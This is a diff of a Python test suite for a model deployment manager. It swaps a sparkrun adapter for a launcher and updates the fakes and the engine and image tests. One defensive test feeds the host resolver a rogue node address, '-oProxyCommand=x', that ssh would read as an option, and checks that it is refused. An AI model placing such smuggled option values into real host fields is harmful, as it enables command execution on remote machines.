@@ -1,13 +1,11 @@
-"""Agent F: deployment manager, sparkrun adapter, lifecycle, Docker.
+"""Agent F: deployment manager, the launcher it drives, lifecycle, Docker.
 
 Organised against the acceptance list in agents/F-deploy.md. Tests that shell
-out to a real sparkrun or a real docker are marked and skip when those are
-absent; everything else runs anywhere.
+out to a real docker are marked and skip when it is absent; everything else
+runs anywhere.
 """
 
 from __future__ import annotations
-
-import pathlib
 
 import dataclasses
 
@@ -31,10 +29,9 @@ from backend.contracts import (  # noqa: E402
     Deployment,
     DeploymentPort,
     DeploymentState as S,
+    EngineOptions,
     Modality,
     NodeState,
-    ParallelismKind,
-    ParallelismPlan,
 )
 from backend.models.deploy import (  # noqa: E402
     DeploymentManager,
@@ -42,27 +39,35 @@ from backend.models.deploy import (  # noqa: E402
     DuplicateDeployment,
     EventBus,
     IllegalTransition,
-    LaunchError,
     LaunchRefused,
-    SparkrunAdapter,
-    SparkrunNotInstalled,
     StubDeploymentManager,
-    backend_origin,
 )
 from backend.models.deploy import events as ev  # noqa: E402
 from backend.models.deploy import health  # noqa: E402
-from backend.models.deploy import recipes  # noqa: E402
-from backend.models.deploy.flags import KNOBS_BY_NAME, RUNTIMES  # noqa: E402
+from backend.models.deploy.progress import LaunchProgress  # noqa: E402
+from backend.models.Drate_infrince.command import WorkloadStart  # noqa: E402
+from backend.models.Drate_infrince.engines import ENGINES
+from backend.models.Drate_infrince.engines.sglang import MARKERS as SGLANG_MARKERS
+from backend.models.Drate_infrince.engines.tts import MARKERS as TTS_MARKERS
+from backend.models.Drate_infrince.engines.vllm import MARKERS as VLLM_MARKERS
+from backend.models.Drate_infrince.images import image_for  # noqa: E402
 from backend.models.deploy.fsm import LEGAL, SERVING, TERMINAL  # noqa: E402
-from backend.models.deploy.recipes import materialize, synthesize  # noqa: E402
-from backend.models.deploy.sparkrun import default_served_name, is_oom  # noqa: E402
+from backend.models.Drate_infrince.launcher import (  # noqa: E402
+    BASE_PORT,
+    LaunchError,
+    LaunchResult,
+    Launcher,
+    backend_origin,
+    default_served_name,
+    is_oom,
+)
+from tests.unit.fakes import FakeAgentClient  # noqa: E402
+from tests.unit.fakes import FakeRegistry as _ScriptedRegistry  # noqa: E402
 from tests import fixtures as fx  # noqa: E402
 
 REPO = Path(__file__).resolve().parents[2]
-HAVE_SPARKRUN = shutil.which("sparkrun") is not None
 HAVE_DOCKER = shutil.which("docker") is not None
 
-needs_sparkrun = pytest.mark.skipif(not HAVE_SPARKRUN, reason="sparkrun not installed")
 needs_docker = pytest.mark.skipif(not HAVE_DOCKER, reason="docker not installed")
 
 
@@ -71,17 +76,10 @@ needs_docker = pytest.mark.skipif(not HAVE_DOCKER, reason="docker not installed"
 # --------------------------------------------------------------------------
 
 
-class FakeRegistry:
-    """RegistryPort over a mutable dict of NodeState."""
-
-    def __init__(self, *profiles):
-        self._nodes = {p.node_id: fx.node_state(p) for p in profiles}
-
-    def list_nodes(self) -> list[NodeState]:
-        return list(self._nodes.values())
-
-    def get_node(self, node_id: str) -> NodeState | None:
-        return self._nodes.get(node_id)
+class FakeRegistry(_ScriptedRegistry):
+    """RegistryPort over a mutable dict of NodeState: `fakes.FakeRegistry`
+    (which the scripted agent client addresses nodes from) plus the two
+    mutations the manager's watch loop is tested against."""
 
     def healthy_nodes(self) -> list[NodeState]:
         return [n for n in self._nodes.values() if n.healthy]
@@ -115,167 +113,201 @@ class FakeLiveRegistry(FakeRegistry):
         return self._allocatable.get(node_id)
 
 
-class FakeAdapter(SparkrunAdapter):
-    """SparkrunAdapter with the subprocess calls replaced.
-
-    Subclassed rather than mocked so render_command, recipe synthesis and host
-    resolution are the real code under test; only the four methods that shell
-    out are swapped.
+class FakeLauncher:
+    """`Launcher` with the node agents replaced, by composition rather than
+    subclassing: `preview` and `hosts_for` are the real code (`_real`, over a
+    `FakeAgentClient` that is never asked), so every knob the manager passes
+    still reaches the real renderer; only the verbs that would talk to a
+    node -- launch, is_running, stop, logs, post_mortem -- are scripted.
     """
 
-    def __init__(self, *args, **kwargs):
-        self.fail_with: LaunchError | None = kwargs.pop("fail_with", None)
-        super().__init__(*args, **kwargs)
+    def __init__(self, registry, *, fail_with: LaunchError | None = None):
+        self._real = Launcher(registry, agent=FakeAgentClient(registry))
+        self.base_port = BASE_PORT
+        self.fail_with = fail_with
         self.running: set[str] = set()
+        #: Rank 0's argv per launch, for the tests that read a flag back.
         self.launches: list[list[str]] = []
+        #: Every rank's rendered `WorkloadStart` per launch -- argv AND env,
+        #: because the runtime key travels in env and never in argv.
+        self.starts: list[list[WorkloadStart]] = []
         self.stops: list[str] = []
         self.log_tail = ""
-        #: Every log follower this adapter has handed out, so a test can ask
-        #: whether the manager closed them. One left running holds a `docker
-        #: exec` open on the node.
+        #: Every log follower this launcher has handed out, so a test can ask
+        #: whether the manager closed them. One left running holds a followed
+        #: `GET .../logs` open on the node.
         self.streams: list["_FakeLogStream"] = []
+        #: The lines the launcher reports while the image and the weights
+        #: arrive on each node. A fake that swallowed them would let the
+        #: manager's log keeping pass a test it does not exercise.
         self.launch_output: list[str] = [
-            "Ensuring container image is available locally...",
-            "Ensuring model %s is available locally..." % "the-model",
+            "spark-01: pulling ghcr.io/pizzaman213/derate/vllm-audio:latest 1/3 layers",
+            "spark-01: weights are local",
+        ]
+        #: The same two changes as readings, which is how the launcher's own
+        #: phases reach the record (`source="launcher"`).
+        self.launch_readings: list[LaunchProgress] = [
+            LaunchProgress("preparing", "spark-01: pulling the image", source="launcher"),
+            LaunchProgress("downloading", "spark-01: weights are local", source="launcher"),
         ]
         self.stop_confirms = True
+        #: What the followed log prints when the engine is stopped: the
+        #: SIGTERM traceback a real engine writes on its way out, delivered
+        #: to every open stream by `stop` before it returns. Empty by default.
+        self.stop_lines: list[str] = []
+        #: Seconds `stop` spends after printing them, the way `docker stop`
+        #: does, so the ready-waiter has time to read them first.
+        self.stop_delay = 0.0
         #: Seconds `launch` spends before it returns, so a test can spend part
         #: of the launch budget inside the launcher the way a real image pull
         #: and weight download do.
         self.launch_delay = 0.0
-        #: The recipe body rendered for each launch. The real adapter writes
-        #: it to disk; this keeps it where a test can read what the runtime
-        #: was actually asked for.
-        self.recipes: list[str] = []
-        self._counter = 0
-        # M-16: cluster ids whose check-job a wedged host cannot answer.
-        # is_running() must read this as unknown (None), not as False.
+        # M-16: workload ids whose node cannot be asked. is_running() must
+        # read this as unknown (None), not as False.
         self.unknown: set[str] = set()
+        #: rank -> tail for `post_mortem`; None means rank 0 says `log_tail`.
+        self.post_mortems: dict[int, str] | None = None
+        self._counter = 0
 
-    def available(self) -> bool:
-        return True
+    # -- the real code ----------------------------------------------------------
+
+    def hosts_for(self, node_ids):
+        return self._real.hosts_for(node_ids)
+
+    def preview(self, plan, shape, runtime, ctx, max_seqs, **kwargs):
+        return self._real.preview(plan, shape, runtime, ctx, max_seqs, **kwargs)
+
+    def image_for(self, runtime, node_ids):
+        return self._real.image_for(runtime, node_ids)
+
+    def version(self):
+        return None
+
+    # -- the verbs that would reach a node -----------------------------------------
 
     def launch(
         self, plan, shape, runtime, ctx, max_seqs, *, served_name=None, port=None,
         gpu_memory_utilization=None, kv_cache_memory_bytes=None, speculative=None,
-        on_output=None, extra_args=(), custom_command=(),
+        on_output=None, on_progress=None, extra_args=(), custom_command=(),
         enforce_eager=False, cudagraph_capture_sizes=None, kv_dtype=None,
         quantization=None, nccl_env=None, runtime_api_key=None, revision=None,
-        speculative_tokens=0,
+        speculative_tokens=0, trust_remote_code=False, engine_options=None,
+        original_window=None, image=None, deployment_id="",
     ):
+        # Spelled out rather than **kw, so a kwarg the manager stops or
+        # starts passing is a TypeError here rather than a silent drop.
         if self.fail_with is not None:
             raise self.fail_with
         if self.launch_delay:
             time.sleep(self.launch_delay)
-        # The real adapter streams sparkrun's output line by line while the
-        # image and the weights arrive. A fake that swallowed it would let the
-        # manager's progress reporting pass a test it does not exercise, so
-        # this says the two things sparkrun says on the way through.
         for line in self.launch_output:
             if on_output is not None:
                 on_output(line)
-        self._counter += 1
-        cluster_id = "sparkrun_%012x" % self._counter
-        # Rendered exactly as the real adapter renders it, including the
-        # per-launch share: a fake that dropped it would let the manager pass
-        # a utilization nothing ever checks.
-        recipe = self.recipe_for(
-            plan, shape, runtime, ctx, max_seqs, served_name=served_name, port=port,
-            gpu_memory_utilization=gpu_memory_utilization,
-            # Rendered exactly as the real adapter renders it, for the same
-            # reason the share above is: a fake that dropped the KV budget
-            # would let the manager pass a number nothing ever checks.
-            kv_cache_memory_bytes=kv_cache_memory_bytes,
-            # And again for the same reason: a fake that dropped the
-            # speculative spec would let the manager pass a --speculative-config
-            # that never reaches a recipe, while the fit gate had already
-            # charged the draft's weights against the launch.
-            speculative=speculative,
-            extra_args=extra_args,
-            custom_command=custom_command,
-            enforce_eager=enforce_eager,
-            cudagraph_capture_sizes=cudagraph_capture_sizes,
-            # Same reason as the KV BYTE budget four lines up, and the one
-            # that actually bit: the gate sizes the cache at this WIDTH and
-            # then passes the halved budget. A fake that dropped the width
-            # would let the manager pass a cap with no width and the test
-            # suite would agree with the bug.
-            kv_dtype=kv_dtype,
-            # Same reason as the width above, one term heavier: the gate
-            # prices the WEIGHTS at this scheme, and bytes-per-parameter
-            # differs by 3.5x between bf16 and nvfp4. A fake that dropped it
-            # would let the manager pass a scheme that reaches no recipe while
-            # the verdict had already been computed at it.
-            quantization=quantization,
-            # Same reason as every other pass-through here: a fake that
-            # dropped it would let the manager pass NCCL settings that reach
-            # no recipe, while the refusal above had already approved them.
-            nccl_env=nccl_env,
-            runtime_api_key=runtime_api_key,
-            revision=revision,
-            speculative_tokens=speculative_tokens,
-        )
-        self.recipes.append(recipe.content)
-        materialize(recipe)
-        argv = self.render_command(
-            plan, shape, runtime, ctx, max_seqs, served_name=served_name, port=port,
-            recipe=recipe, gpu_memory_utilization=gpu_memory_utilization,
-        )
-        self.launches.append(argv)
-        self.running.add(cluster_id)
+        for reading in self.launch_readings:
+            if on_progress is not None:
+                on_progress(reading)
         hosts = self.hosts_for(plan.node_ids)
         chosen = port if port is not None else self.base_port
-        from backend.models.deploy.sparkrun import LaunchResult
-
+        # Rendered through the real renderer, with every knob the manager
+        # passed: a fake that dropped the share, the KV budget, the width,
+        # the quantization scheme, the speculative spec or the NCCL settings
+        # would let the manager pass a value nothing ever checks, while the
+        # fit verdict had already been computed at it.
+        self._counter += 1
+        workload_id = "dw-%012x" % self._counter
+        starts = self._real.preview(
+            plan, shape, runtime, ctx, max_seqs,
+            served_name=served_name, port=chosen,
+            gpu_memory_utilization=gpu_memory_utilization,
+            kv_cache_memory_bytes=kv_cache_memory_bytes, speculative=speculative,
+            extra_args=extra_args, custom_command=custom_command,
+            enforce_eager=enforce_eager, cudagraph_capture_sizes=cudagraph_capture_sizes,
+            kv_dtype=kv_dtype, quantization=quantization, nccl_env=nccl_env,
+            runtime_api_key=runtime_api_key, revision=revision,
+            speculative_tokens=speculative_tokens, trust_remote_code=trust_remote_code,
+            engine_options=engine_options if engine_options is not None else EngineOptions(),
+            original_window=original_window, image=image,
+        )
+        self.starts.append(starts)
+        self.launches.append(list(starts[0].argv))
+        self.running.add(workload_id)
         return LaunchResult(
-            cluster_id=cluster_id,
+            workload_id=workload_id,
             head_host=hosts[0],
             backend_url="http://%s:%d/v1" % (hosts[0], chosen),
             port=chosen,
             hosts=hosts,
-            recipe_path=Path(self.recipe_dir) / "fake.yaml",
-            argv=argv,
-            raw="Cluster:   %s\n" % cluster_id,
+            ranks=[
+                {
+                    "node_id": node_id, "host": host, "rank": rank,
+                    "container": "derate-%s-r%d" % (workload_id, rank), "gpu_ids": None,
+                }
+                for rank, (node_id, host) in enumerate(zip(plan.node_ids, hosts))
+            ],
+            image=starts[0].image,
+            image_id="sha256:fake",
+            engine_version="unpinned",
+            rendezvous=None,
+            starts=starts,
+            argv=list(starts[0].argv),
         )
 
-    def check_job(self, cluster_id, *, hosts=None, timeout=60.0):
-        if cluster_id in self.unknown:
-            return {"running": None, "cluster_id": cluster_id, "error": "check-job timed out"}
-        return {"running": cluster_id in self.running, "cluster_id": cluster_id}
+    def is_running(self, workload_id, *, hosts=None, timeout=10.0):
+        if workload_id in self.unknown:
+            return None
+        return workload_id in self.running
 
-    def stop(self, cluster_id, *, hosts=None):
-        self.stops.append(cluster_id)
+    def stop(self, workload_id, *, hosts=None, grace_s=10):
+        self.stops.append(workload_id)
+        for stream in self.streams:
+            if stream.alive:
+                for line in self.stop_lines:
+                    stream.on_line(line)
+        if self.stop_delay:
+            time.sleep(self.stop_delay)
         if self.stop_confirms:
-            self.running.discard(cluster_id)
+            self.running.discard(workload_id)
             return True, "stopped"
         return False, "stop failed"
 
-    def logs(self, cluster_id, *, hosts=None, tail=200, timeout=30.0):
+    def logs(self, workload_id, *, hosts=None, tail=200, timeout=10.0):
         return self.log_tail
 
-    def stream_logs(self, cluster_id, *, hosts=None, tail=60, on_line=None):
+    log_snapshot = logs
+
+    def post_mortem(self, workload_id, *, hosts=None, tail=300):
+        if self.post_mortems is not None:
+            return dict(self.post_mortems)
+        return {0: self.log_tail} if self.log_tail else {}
+
+    def stream_logs(self, workload_id, *, hosts=None, tail=60, on_line=None):
         """A follower that delivers what `log_tail` holds, then stays open.
 
-        The real one is a `tail -f` inside the container: it keeps running,
-        which is why the manager closes it rather than waiting for it. A fake
-        that reported itself dead would send the manager round its retry loop
-        for no reason, so this one is alive until it is closed.
+        The real one follows the head rank's log on the node: it keeps
+        running, which is why the manager closes it rather than waiting for
+        it. A fake that reported itself dead would send the manager round its
+        retry loop for no reason, so this one is alive until it is closed.
         """
         for line in (self.log_tail or "").splitlines():
             if on_line is not None and line.strip():
                 on_line(line)
-        return _FakeLogStream(self)
+        return _FakeLogStream(self, on_line)
 
 
 class _FakeLogStream:
-    def __init__(self, adapter: "FakeAdapter") -> None:
+    def __init__(self, adapter: "FakeLauncher", on_line=None) -> None:
         self.adapter = adapter
         self.closed = False
+        self._on_line = on_line
         adapter.streams.append(self)
 
     @property
     def alive(self) -> bool:
         return not self.closed
+
+    def on_line(self, line: str) -> None:
+        if self._on_line is not None:
+            self._on_line(line)
 
     def close(self) -> None:
         self.closed = True
@@ -300,12 +332,7 @@ class FakeProbe:
 
 def make_manager(tmp_path, *, registry=None, probe=None, **kwargs) -> DeploymentManager:
     registry = registry or FakeRegistry(fx.SPARK_01, fx.SPARK_02)
-    adapter = FakeAdapter(registry, recipe_dir=tmp_path / "recipes")
-    # Every port free unless a test says otherwise. The real check binds, so
-    # left in it would make port assertions depend on what else happens to be
-    # listening on the machine running the suite -- which on the live box is a
-    # coordinator on 8088 and whatever is holding 8100.
-    kwargs.setdefault("port_free_fn", lambda port: True)
+    adapter = FakeLauncher(registry)
     # setdefault, not fixed: a test about what happens when readiness runs out
     # has to be able to shorten the wait rather than spend the default on it.
     kwargs.setdefault("ready_poll_interval_s", 0.01)
@@ -352,8 +379,8 @@ def test_wont_fit_never_launches_and_the_reason_is_verbatim(tmp_path):
     assert excinfo.value.fit is fit
     assert manager.adapter.launches == []
     assert manager.list() == []
-    # Not even a recipe file was written.
-    assert not (tmp_path / "recipes").exists()
+    # Not even a command was rendered.
+    assert manager.adapter.starts == []
 
     refusals = drain(manager.bus, ev.LAUNCH_REFUSED)
     assert len(refusals) == 1
@@ -380,90 +407,9 @@ def test_fits_degraded_still_launches(tmp_path):
     manager.close()
 
 
-# ==========================================================================
-# Acceptance: render_command produces the correct sparkrun invocation for
-# pipeline parallel across two hosts, verified against real sparkrun flags.
-# ==========================================================================
-
-
-def test_render_command_pipeline_parallel_across_two_hosts(tmp_path):
-    adapter = FakeAdapter(
-        FakeRegistry(fx.SPARK_01, fx.SPARK_02), recipe_dir=tmp_path / "recipes"
-    )
-    argv = adapter.render_command(fx.pp2_plan(), fx.GPT_OSS_120B, "vllm", 65536, 512)
-
-    assert argv[0] == "sparkrun"
-    assert argv[1] == "run"
-    assert argv[2].endswith(".yaml")
-
-    def value_after(flag: str) -> str:
-        return argv[argv.index(flag) + 1]
-
-    # node_ids resolved to the addresses sparkrun connects to, head first.
-    assert value_after("--hosts") == "%s,%s" % (fx.SPARK_01.address, fx.SPARK_02.address)
-    assert value_after("--tp") == "1"
-    assert value_after("--pp") == "2"
-    assert value_after("--max-model-len") == "65536"
-    assert value_after("--served-model-name") == "gpt-oss-120b"
-    assert value_after("--port") == "8100"
-    assert value_after("--gpu-mem") == "0.90"
-    # There is no --max-num-seqs flag in sparkrun; concurrency rides -o.
-    assert "-o" in argv and "max_num_seqs=512" in argv
-    assert "--max-num-seqs" not in argv
-    # Detached, so the launcher returns instead of streaming logs forever.
-    assert argv[-1] == "--no-follow"
-
-
-def test_render_command_is_pure(tmp_path):
-    """No subprocess, no filesystem, same answer every time."""
-    adapter = FakeAdapter(
-        FakeRegistry(fx.SPARK_01, fx.SPARK_02), recipe_dir=tmp_path / "recipes"
-    )
-    first = adapter.render_command(fx.pp2_plan(), fx.GPT_OSS_120B, "vllm", 65536, 512)
-    second = adapter.render_command(fx.pp2_plan(), fx.GPT_OSS_120B, "vllm", 65536, 512)
-    assert first == second
-    assert not (tmp_path / "recipes").exists()
-    assert adapter.launches == []
-
-
-def test_render_command_sglang_uses_its_own_concurrency_key(tmp_path):
-    adapter = FakeAdapter(FakeRegistry(fx.SPARK_01), recipe_dir=tmp_path / "recipes")
-    argv = adapter.render_command(fx.single_node_plan(), fx.QWEN3_30B_A3B, "sglang", 32768, 128)
-    assert "max_running_requests=128" in argv
-    assert "max_num_seqs=128" not in argv
-
-
-def test_render_command_omits_default_parallelism_overrides(tmp_path):
-    """EP=1 and DP=1 are not sent: sparkrun hashes non-default parallelism
-    into the cluster_id, so sending an explicit 1 would change the handle."""
-    adapter = FakeAdapter(FakeRegistry(fx.SPARK_01, fx.SPARK_02), recipe_dir=tmp_path / "r")
-    argv = adapter.render_command(fx.pp2_plan(), fx.GPT_OSS_120B, "vllm", 65536, 512)
-    assert not any(a.startswith("expert_parallel=") for a in argv)
-    assert not any(a.startswith("data_parallel=") for a in argv)
-
-
-def test_render_command_sends_expert_parallel_when_planned(tmp_path):
-    plan = ParallelismPlan(
-        kind=ParallelismKind.EXPERT,
-        tensor_parallel=1,
-        pipeline_parallel=1,
-        expert_parallel=2,
-        data_parallel=1,
-        node_ids=["spark-01", "spark-02"],
-        reason="Expert parallel across 2 nodes.",
-        measured_link_gbps=48.0,
-        rejected=[],
-    )
-    adapter = FakeAdapter(FakeRegistry(fx.SPARK_01, fx.SPARK_02), recipe_dir=tmp_path / "r")
-    argv = adapter.render_command(plan, fx.GPT_OSS_120B, "vllm", 32768, 256)
-    assert "expert_parallel=2" in argv
-    recipe = adapter.recipe_for(plan, fx.GPT_OSS_120B, "vllm", 32768, 256)
-    assert "--enable-expert-parallel" in recipe.content
-
-
 def test_hosts_for_refuses_an_address_ssh_would_read_as_an_option(tmp_path):
     rogue = dataclasses.replace(fx.SPARK_02, address="-oProxyCommand=x")
-    adapter = FakeAdapter(FakeRegistry(fx.SPARK_01, rogue), recipe_dir=tmp_path / "r")
+    adapter = FakeLauncher(FakeRegistry(fx.SPARK_01, rogue))
     with pytest.raises(ValueError, match="no usable address"):
         adapter.hosts_for(["spark-01", "spark-02"])
 
@@ -484,101 +430,8 @@ def test_a_launch_onto_an_unusable_address_fails_with_the_refusal_verbatim(tmp_p
 def test_unknown_node_id_falls_back_to_the_id_itself(tmp_path):
     """Node ids are hostnames in practice. An unknown one is used verbatim
     rather than blocking a launch on a registry that has not caught up."""
-    adapter = FakeAdapter(FakeRegistry(fx.SPARK_01), recipe_dir=tmp_path / "r")
+    adapter = FakeLauncher(FakeRegistry(fx.SPARK_01))
     assert adapter.hosts_for(["spark-01", "spark-99"]) == [fx.SPARK_01.address, "spark-99"]
-
-
-def test_flag_table_is_the_only_place_flags_are_spelled():
-    """Guard against flags creeping back into the code as string literals."""
-    source = (REPO / "derate" / "core" / "backend" / "models" / "deploy" / "sparkrun.py").read_text()
-    for knob in KNOBS_BY_NAME.values():
-        if knob.cli_flag:
-            assert knob.cli_flag not in source, (
-                "%s is hardcoded in sparkrun.py; it belongs in flags.py" % knob.cli_flag
-            )
-
-
-# ==========================================================================
-# The synthesized recipe. The reason it exists: a stock recipe silently drops
-# overrides its command template does not mention.
-# ==========================================================================
-
-
-def test_synthesized_recipe_templates_every_knob_we_override(tmp_path):
-    recipe = synthesize(
-        fx.GPT_OSS_120B,
-        fx.pp2_plan(),
-        "vllm",
-        65536,
-        512,
-        "gpt-oss-120b",
-        port=8100,
-        gpu_memory_utilization=0.90,
-        recipe_dir=tmp_path,
-    )
-    body = recipe.content
-    # Every CLI flag we send writes one of these recipe keys. If the command
-    # template does not reference the key, sparkrun accepts the flag, exits
-    # zero, and the value never reaches the runtime.
-    for key in (
-        "tensor_parallel",
-        "pipeline_parallel",
-        "max_model_len",
-        "max_num_seqs",
-        "port",
-        "served_model_name",
-        "gpu_memory_utilization",
-    ):
-        assert "{%s}" % key in body, "recipe command drops %s" % key
-        assert "\n  %s:" % key in body, "recipe defaults omit %s" % key
-    assert "model: openai/gpt-oss-120b" in body
-    assert "runtime: vllm" in body
-    assert "min_nodes: 2" in body
-
-
-def test_the_tts_recipe_runs_derates_own_server_and_templates_every_knob(tmp_path):
-    """The third runtime, and the only command template that is ours.
-
-    Two separate claims, and the second is the one that bites. `runtime: vllm`
-    in a tts recipe is deliberate -- sparkrun's runtime field selects its
-    orchestration plugin, and every plugin renders an explicit `command:`
-    verbatim, so this borrows the one whose solo path is "run this container
-    with this command" and brings its own command. And because
-    `render_command` emits every knob for every runtime, a key the template
-    does not mention is accepted by sparkrun, exits zero, and never reaches
-    the server.
-    """
-    recipe = synthesize(
-        fx.AUDIO8_TTS_0_6B,
-        fx.single_node_plan(),
-        "tts",
-        2048,
-        1,
-        "audio8-tts",
-        port=8100,
-        gpu_memory_utilization=0.90,
-        recipe_dir=tmp_path,
-    )
-    body = recipe.content
-    assert "python3 -m control_plane.runtimes.tts" in body
-    assert "vllm serve" not in body and "sglang" not in body
-    for key in (
-        "tensor_parallel",
-        "pipeline_parallel",
-        "max_model_len",
-        "max_num_seqs",
-        "port",
-        "served_model_name",
-        "gpu_memory_utilization",
-    ):
-        assert "{%s}" % key in body, "recipe command drops %s" % key
-        assert "\n  %s:" % key in body, "recipe defaults omit %s" % key
-    # The remote code is the model: these checkpoints ship their own
-    # architecture. Still opt-in (R2): the flag is the deployment's field,
-    # never part of the template.
-    assert "--trust-remote-code" not in body
-    assert "runtime: vllm" in body
-    assert "min_nodes: 1" in body
 
 
 def test_the_vllm_image_is_the_one_that_can_read_an_audio_file():
@@ -595,50 +448,47 @@ def test_the_vllm_image_is_the_one_that_can_read_an_audio_file():
     two packages, and its build asserts the 44.1 kHz -> 16 kHz resample the
     upstream one cannot do.
     """
-    spec = RUNTIMES["vllm"]
+    spec = ENGINES["vllm"]
     assert spec.default_image == "ghcr.io/pizzaman213/derate/vllm-audio:latest"
     assert spec.default_image_env == "DERATE_VLLM_IMAGE"
     # Still one knob, and it still points anywhere: the operator who wants
     # exactly the upstream image can have it.
     upstream = "ghcr.io/spark-arena/dgx-vllm-eugr-nightly:latest"
-    assert recipes.container_image(spec, {"DERATE_VLLM_IMAGE": upstream}) == upstream
-    assert recipes.container_image(spec, {}) == spec.default_image
+    assert image_for(spec, "", {"DERATE_VLLM_IMAGE": upstream}) == upstream
+    assert image_for(spec, "", {}) == spec.default_image
 
 
 def test_sglangs_runtime_spec_fields(tmp_path):
     """The sglang counterpart to the vLLM test above -- direct assertions on
     the data, not just the behavior it drives. Every sglang-specific launch
     detail in this project flows through these fields and nothing branches
-    on the string "sglang" anywhere else in `sparkrun.py`/`recipes.py`, so a
+    on the string "sglang" anywhere else in the engine renderers, so a
     wrong value here is a wrong launch with no other test to catch it."""
-    spec = RUNTIMES["sglang"]
+    spec = ENGINES["sglang"]
     # Pinned by digest as well as tag (M-series image hardening): a tag can be
     # repushed, a digest cannot.
     assert spec.default_image.startswith("scitrera/dgx-spark-sglang:0.5.9-t5@sha256:")
     assert spec.default_image_env == "DERATE_SGLANG_IMAGE"
-    # sglang's own name for concurrency, not vLLM's max_num_seqs -- this is
-    # what `test_render_command_sglang_uses_its_own_concurrency_key` already
-    # exercises behaviorally; this is the same fact, read directly.
-    assert spec.max_seqs_key == "max_running_requests"
+    # sglang's own name for concurrency, not vLLM's max_num_seqs -- the
+    # renderer tests exercise this behaviorally; this is the same fact, read
+    # directly.
+    assert spec.max_seqs_arg == "--max-running-requests"
     assert spec.expert_parallel_arg == "--enable-ep-moe"
     # No flag exists to carry one, so the fit gate still prices speculative
     # decoding and the launch path refuses it outright -- never estimated.
     assert spec.speculative_config_arg is None
     # Every flag sglang's launch actually reads; a rendering test proves these
-    # reach a command, this proves the template names them at all.
-    for flag in (
-        "--model-path", "--tp-size", "--pp-size", "--context-length",
-        "--max-running-requests", "--mem-fraction-static",
-    ):
-        assert flag in spec.command_template
-    assert "python3 -m sglang.launch_server" in spec.command_template
-    assert "python3 -m sglang.launch_server" in spec.custom_command_prefix
+    # reach a command, this proves the table names them at all.
+    assert (spec.model_arg, spec.tp_arg, spec.pp_arg, spec.context_arg, spec.gpu_util_arg) == (
+        "--model-path", "--tp-size", "--pp-size", "--context-length", "--mem-fraction-static",
+    )
+    assert spec.binary == ("python3", "-m", "sglang.launch_server")
 
     # The one knob, proven to actually move: the operator's override reaches
     # the rendered image, and the default stands without one.
     custom = "my-registry/sglang:dev"
-    assert recipes.container_image(spec, {"DERATE_SGLANG_IMAGE": custom}) == custom
-    assert recipes.container_image(spec, {}) == spec.default_image
+    assert image_for(spec, "", {"DERATE_SGLANG_IMAGE": custom}) == custom
+    assert image_for(spec, "", {}) == spec.default_image
 
 
 def test_the_audio_dockerfile_builds_on_the_image_it_is_a_layer_over():
@@ -661,7 +511,7 @@ def test_a_runtime_that_cannot_shard_refuses_the_degrees_before_the_launch():
     starts one server, and sits in LAUNCHING until the health timeout. The
     refusal has to come from the runtime table, which is the only thing that
     knows."""
-    from backend.models.deploy.flags import sharding_refusal
+    from backend.models.Drate_infrince.flags import sharding_refusal
 
     assert sharding_refusal("tts", 1, 1) is None
     for degrees in ((2, 1, 1, 1), (1, 2, 1, 1), (1, 1, 2, 1), (1, 1, 1, 2)):
@@ -678,7 +528,7 @@ def test_a_runtime_that_cannot_shard_refuses_the_degrees_before_the_launch():
 
 
 def test_render_cudagraph_capture_sizes_renders_plain_space_separated_ints():
-    from backend.models.deploy.flags import render_cudagraph_capture_sizes
+    from backend.models.Drate_infrince.flags import render_cudagraph_capture_sizes
 
     assert render_cudagraph_capture_sizes([1, 2, 4, 8]) == "1 2 4 8"
     # Every element round-trips through int() before rendering, so there is
@@ -698,14 +548,14 @@ def test_render_cudagraph_capture_sizes_renders_plain_space_separated_ints():
     ],
 )
 def test_render_cudagraph_capture_sizes_rejects_bad_input(sizes):
-    from backend.models.deploy.flags import render_cudagraph_capture_sizes
+    from backend.models.Drate_infrince.flags import render_cudagraph_capture_sizes
 
     with pytest.raises(ValueError):
         render_cudagraph_capture_sizes(sizes)
 
 
 def test_only_vllm_is_told_about_graph_capture_trim():
-    from backend.models.deploy.flags import graph_capture_refusal
+    from backend.models.Drate_infrince.flags import graph_capture_refusal
 
     assert graph_capture_refusal("vllm", True, None) is None
     assert graph_capture_refusal("vllm", False, (1, 2, 4)) is None
@@ -722,487 +572,10 @@ def test_only_vllm_is_told_about_graph_capture_trim():
         assert graph_capture_refusal(runtime, False, None) is None
 
 
-def test_enforce_eager_reaches_the_generated_command(tmp_path):
-    recipe = synthesize(
-        fx.GPT_OSS_120B, fx.pp2_plan(), "vllm", 65536, 512, "gpt-oss-120b",
-        port=8100, gpu_memory_utilization=0.9, recipe_dir=tmp_path,
-        enforce_eager=True,
-    )
-    assert "--enforce-eager" in recipe.content
-
-
-def test_no_enforce_eager_means_no_change_to_the_command(tmp_path):
-    baseline = synthesize(
-        fx.GPT_OSS_120B, fx.pp2_plan(), "vllm", 65536, 512, "gpt-oss-120b",
-        port=8100, gpu_memory_utilization=0.9, recipe_dir=tmp_path,
-    )
-    assert "--enforce-eager" not in baseline.content
-
-
-def test_cudagraph_capture_sizes_reach_the_generated_command(tmp_path):
-    """Like kv_cache_memory_bytes and speculative_config, the command block
-    keeps the `{cudagraph_capture_sizes}` placeholder literally -- sparkrun's
-    own recipe engine substitutes it from `defaults:` when it runs the
-    recipe, not this process. So the two things to check are that the
-    placeholder was appended to the command at all, and that `defaults:`
-    carries the rendered value it will be filled in with."""
-    recipe = synthesize(
-        fx.GPT_OSS_120B, fx.pp2_plan(), "vllm", 65536, 512, "gpt-oss-120b",
-        port=8100, gpu_memory_utilization=0.9, recipe_dir=tmp_path,
-        cudagraph_capture_sizes=(1, 2, 4, 8),
-    )
-    assert "--cudagraph-capture-sizes {cudagraph_capture_sizes}" in recipe.content
-    # Plain digits and spaces, never JSON-quoted like speculative_config --
-    # the rendered value never starts with `{`.
-    assert "cudagraph_capture_sizes: 1 2 4 8" in recipe.content
-
-
-def test_cudagraph_capture_sizes_not_told_to_sglang_or_tts(tmp_path):
-    """Neither runtime has cudagraph_capture_sizes_arg set, so the value is
-    accepted (no refusal lives in synthesize() itself -- that is manager.py's
-    job) but never reaches the command, exactly like speculative_config_arg
-    being None for these two."""
-    recipe = synthesize(
-        fx.QWEN3_30B_A3B, fx.single_node_plan(), "sglang", 8192, 64, "m",
-        port=8100, gpu_memory_utilization=0.9, recipe_dir=tmp_path,
-        cudagraph_capture_sizes=(1, 2, 4),
-    )
-    assert "cudagraph-capture-sizes" not in recipe.content
-    assert "cudagraph_capture_sizes" not in recipe.content
-
-
